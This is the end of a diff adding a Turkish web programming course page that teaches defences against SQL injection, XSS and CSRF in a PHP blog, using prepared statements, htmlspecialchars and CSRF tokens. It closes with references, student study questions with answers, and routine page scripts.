+            <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">&#x27;kullanici_id&#x27;</span>],
+            (<span class="hljs-keyword">int</span>) <span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;kategori_id&#x27;</span>]
+        ]);
+        <span class="hljs-keyword">unset</span>(<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">&#x27;csrf_token&#x27;</span>]); <span class="hljs-comment">// Token yenile</span>
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">&quot;Location: yazilar.php?mesaj=eklendi&quot;</span>);
+        <span class="hljs-keyword">exit</span>;
+    } <span class="hljs-keyword">catch</span> (PDOException <span class="hljs-variable">$e</span>) {
+        <span class="hljs-title function_ invoke__">error_log</span>(<span class="hljs-string">&quot;CRUD hatası: &quot;</span> . <span class="hljs-variable">$e</span>-&gt;<span class="hljs-title function_ invoke__">getMessage</span>()); <span class="hljs-comment">// Log (kullanıcıya gösterme)</span>
+        <span class="hljs-variable">$hata</span> = <span class="hljs-string">&quot;İşlem sırasında bir sorun oluştu.&quot;</span>;
+    }
+}
+
+<span class="hljs-comment">// 4. Güvenli çıktı (XSS koruması)</span>
+<span class="hljs-variable">$yazilar</span> = <span class="hljs-variable">$pdo</span>-&gt;<span class="hljs-title function_ invoke__">query</span>(<span class="hljs-string">&quot;SELECT * FROM yazilar ORDER BY tarih DESC&quot;</span>)-&gt;<span class="hljs-title function_ invoke__">fetchAll</span>();
+<span class="hljs-meta">?&gt;</span>
+&lt;h1&gt;Yazı Yönetimi&lt;/h1&gt;
+&lt;form method=<span class="hljs-string">&quot;post&quot;</span>&gt;
+    <span class="hljs-meta">&lt;?=</span> <span class="hljs-title function_ invoke__">csrfTokenAlani</span>() <span class="hljs-meta">?&gt;</span>
+    &lt;!-- form alanları --&gt;
+&lt;/form&gt;
+&lt;table&gt;
+<span class="hljs-meta">&lt;?php</span> <span class="hljs-keyword">foreach</span> (<span class="hljs-variable">$yazilar</span> <span class="hljs-keyword">as</span> <span class="hljs-variable">$y</span>): <span class="hljs-meta">?&gt;</span>
+    &lt;tr&gt;&lt;td&gt;<span class="hljs-meta">&lt;?=</span> <span class="hljs-title function_ invoke__">htmlspecialchars</span>(<span class="hljs-variable">$y</span>[<span class="hljs-string">&#x27;baslik&#x27;</span>]) <span class="hljs-meta">?&gt;</span>&lt;/td&gt;&lt;/tr&gt;
+<span class="hljs-meta">&lt;?php</span> <span class="hljs-keyword">endforeach</span>; <span class="hljs-meta">?&gt;</span>
+&lt;/table&gt;</code></pre></div><hr>
+<h3>Özet</h3>
+<p>Bu hafta web güvenliğinin üç temel tehdidini ve çözümlerini öğrendik: SQL Injection (prepared statement ile veri ve sorgu ayrımı), XSS (htmlspecialchars ile output encoding) ve CSRF (token mekanizması ile istek doğrulama). Blog projesinin tüm güvenlik katmanını tamamladık.</p>
+<p><strong>Bir sonraki hafta:</strong> Dosya yükleme ve görsel işleme.</p>
+<hr>
+<h3>Ek Kaynaklar</h3>
+<ul>
+<li>OWASP SQL Injection: <a href="https://owasp.org/www-community/attacks/SQL_Injection">https://owasp.org/www-community/attacks/SQL_Injection</a></li>
+<li>OWASP XSS: <a href="https://owasp.org/www-community/attacks/xss/">https://owasp.org/www-community/attacks/xss/</a></li>
+<li>OWASP CSRF: <a href="https://owasp.org/www-community/attacks/csrf">https://owasp.org/www-community/attacks/csrf</a></li>
+</ul>
+<hr>
+<h3>Kaynakça</h3>
+<p>PHP Manual. (t.y.-a). PDO Prepared Statements. <a href="https://www.php.net/manual/en/pdo.prepared-statements.php">https://www.php.net/manual/en/pdo.prepared-statements.php</a></p>
+<p>PHP Manual. (t.y.-b). random_bytes. <a href="https://www.php.net/manual/en/function.random-bytes.php">https://www.php.net/manual/en/function.random-bytes.php</a></p>
+<p>W3Schools. (t.y.-a). PHP htmlspecialchars. <a href="https://www.w3schools.com/php/func_string_htmlspecialchars.asp">https://www.w3schools.com/php/func_string_htmlspecialchars.asp</a></p>
+<hr>
+<h3>Çalışma Soruları</h3>
+<p><strong>S1 (Çoktan Seçmeli):</strong> CSRF token ne işe yarar?</p>
+<div class="choice-list"><div class="choice-item">a) SQL Injection önler</div><div class="choice-item">b) XSS önler</div><div class="choice-item">c) Yetkisiz cross-site istekleri önler</div><div class="choice-item">d) Şifreleri hashler</div><div class="choice-item">e) Dosya yükleme güvenliği sağlar</div></div>
+<div class="answer-block"><button type="button" class="answer-btn" onclick="this.parentElement.classList.toggle('open')">Cevap</button><div class="answer-content"><p><strong>Cevap:</strong> c — CSRF token, kullanıcının bilgisi dışında başka bir siteden gönderilen istekleri engeller.</p></div></div>
+<hr>
+<p><strong>S2 (Doğru/Yanlış):</strong> Prepared statement kullanıldığında kullanıcı girdisi SQL kodu olarak yorumlanabilir.</p>
+<div class="answer-block"><button type="button" class="answer-btn" onclick="this.parentElement.classList.toggle('open')">Cevap</button><div class="answer-content"><p><strong>Cevap:</strong> Yanlış. Prepared statement sorguyu iki aşamada işler: önce SQL yapısı derlenir, sonra parametreler veri olarak gönderilir. Parametreler asla SQL kodu olarak yorumlanmaz.</p></div></div>
+<hr>
+<p><strong>S3 (Boşluk Doldurma):</strong> XSS saldırısını önlemek için PHP&#39;de ______ fonksiyonu kullanılır, bu fonksiyon <code>&lt;</code>, <code>&gt;</code>, <code>&quot;</code>, <code>&#39;</code> ve <code>&amp;</code> karakterlerini HTML entity&#39;lerine dönüştürür.</p>
+<div class="answer-block"><button type="button" class="answer-btn" onclick="this.parentElement.classList.toggle('open')">Cevap</button><div class="answer-content"><p><strong>Cevap:</strong> htmlspecialchars()</p></div></div>
+<hr>
+<p><strong>S4 (Eşleştirme):</strong> Güvenlik tehditleri ile çözümlerini eşleştirin.</p>
+<table>
+<thead>
+<tr>
+<th>Tehdit</th>
+<th>Çözüm</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1. SQL Injection</td>
+<td>A. CSRF token</td>
+</tr>
+<tr>
+<td>2. XSS</td>
+<td>B. Prepared statement</td>
+</tr>
+<tr>
+<td>3. CSRF</td>
+<td>C. htmlspecialchars()</td>
+</tr>
+</tbody></table>
+<div class="answer-block"><button type="button" class="answer-btn" onclick="this.parentElement.classList.toggle('open')">Cevap</button><div class="answer-content"><p><strong>Cevap:</strong> 1-B, 2-C, 3-A</p></div></div>
+</article>
+    <div class="week-nav"><a href="W09.html" class="week-nav-link">&larr; W09: CRUD işlemleri: INSERT, UPDATE, DELETE</a><a href="W11.html" class="week-nav-link">W11: Dosya yükleme, görsel işleme &rarr;</a></div>
+</main>
+
+<script>
+// Theme
+function toggleTheme(){var d=document.documentElement.classList.toggle('dark');document.documentElement.classList.toggle('light',!d);localStorage.setItem('ocw-theme',d?'dark':'light');document.getElementById('icon-sun').classList.toggle('hidden',!d);document.getElementById('icon-moon').classList.toggle('hidden',d)}
+(function(){var d=document.documentElement.classList.contains('dark');document.getElementById('icon-sun').classList.toggle('hidden',!d);document.getElementById('icon-moon').classList.toggle('hidden',d)})();
+
+// Zoom — CSS zoom property, 80%-200%, step 20%
+var _z=parseInt(localStorage.getItem('ocw-zoom')||'100',10);
+function applyZoom(){var m=document.getElementById('content-area');if(!m)return;m.style.zoom=(_z/100);var l=document.getElementById('zoom-level');if(l)l.textContent=_z+'%'}
+function zoomIn(){_z=Math.min(200,_z+20);localStorage.setItem('ocw-zoom',String(_z));applyZoom()}
+function zoomOut(){_z=Math.max(80,_z-20);localStorage.setItem('ocw-zoom',String(_z));applyZoom()}
+function zoomReset(){_z=100;localStorage.setItem('ocw-zoom','100');applyZoom()}
+applyZoom();
+
+// Copy code
+function copyCode(btn){try{var c=btn.closest('.code-block').querySelector('code');navigator.clipboard.writeText(c.textContent).then(function(){btn.textContent='Kopyalandi';setTimeout(function(){btn.innerHTML='<svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg> Kopyala'},1200)})}catch(e){}}
+
+// Sidebar toggle
+function toggleSidebar(){document.getElementById('sidebar').classList.toggle('open');document.getElementById('sidebar-overlay').classList.toggle('hidden')}
+function closeSidebar(){document.getElementById('sidebar').classList.remove('open');document.getElementById('sidebar-overlay').classList.add('hidden')}
+
+// Search
+var _si=null;
+function loadSearchIndex(cb){
+    if(_si)return cb(_si);
+    var depth=document.querySelector('meta[name="depth"]');
+    var prefix=(depth&&depth.content==='1')?'../':'';
+    var s=document.createElement('script');
+    s.src=prefix+'search-index.js';
+    s.onload=function(){_si=window.SEARCH_INDEX;cb(_si)};
+    document.head.appendChild(s);
+}
+function doSearch(q){
+    var box=document.getElementById('search-results');
+    if(!q||q.length<2){box.classList.add('hidden');return}
+    loadSearchIndex(function(idx){
+        var terms=q.toLowerCase().split(/\s+/);
+        var hits=idx.filter(function(item){
+            var hay=(item.code+' '+item.week+' '+item.title+' '+item.text).toLowerCase();
+            return terms.every(function(t){return hay.indexOf(t)!==-1});
+        }).slice(0,12);
+        if(!hits.length){box.innerHTML='<div class="search-empty">Sonuç bulunamadı</div>';box.classList.remove('hidden');return}
+        box.innerHTML=hits.map(function(h){
+            return '<a href="'+h.url+'" class="search-hit" onclick="closeSearch()"><span class="search-hit-badge">'+h.code+' W'+h.week+'</span><span class="search-hit-title">'+h.title+'</span><span class="search-hit-text">'+h.text.substring(0,100)+'...</span></a>'
+        }).join('');
+        box.classList.remove('hidden');
+    });
+}
+function closeSearch(){document.getElementById('search-results').classList.add('hidden');document.getElementById('search-input').value=''}
+document.addEventListener('keydown',function(e){if(e.key==='Escape')closeSearch();if((e.ctrlKey||e.metaKey)&&e.key==='k'){e.preventDefault();document.getElementById('search-input').focus()}});
+</script>
+</body>
+</html>
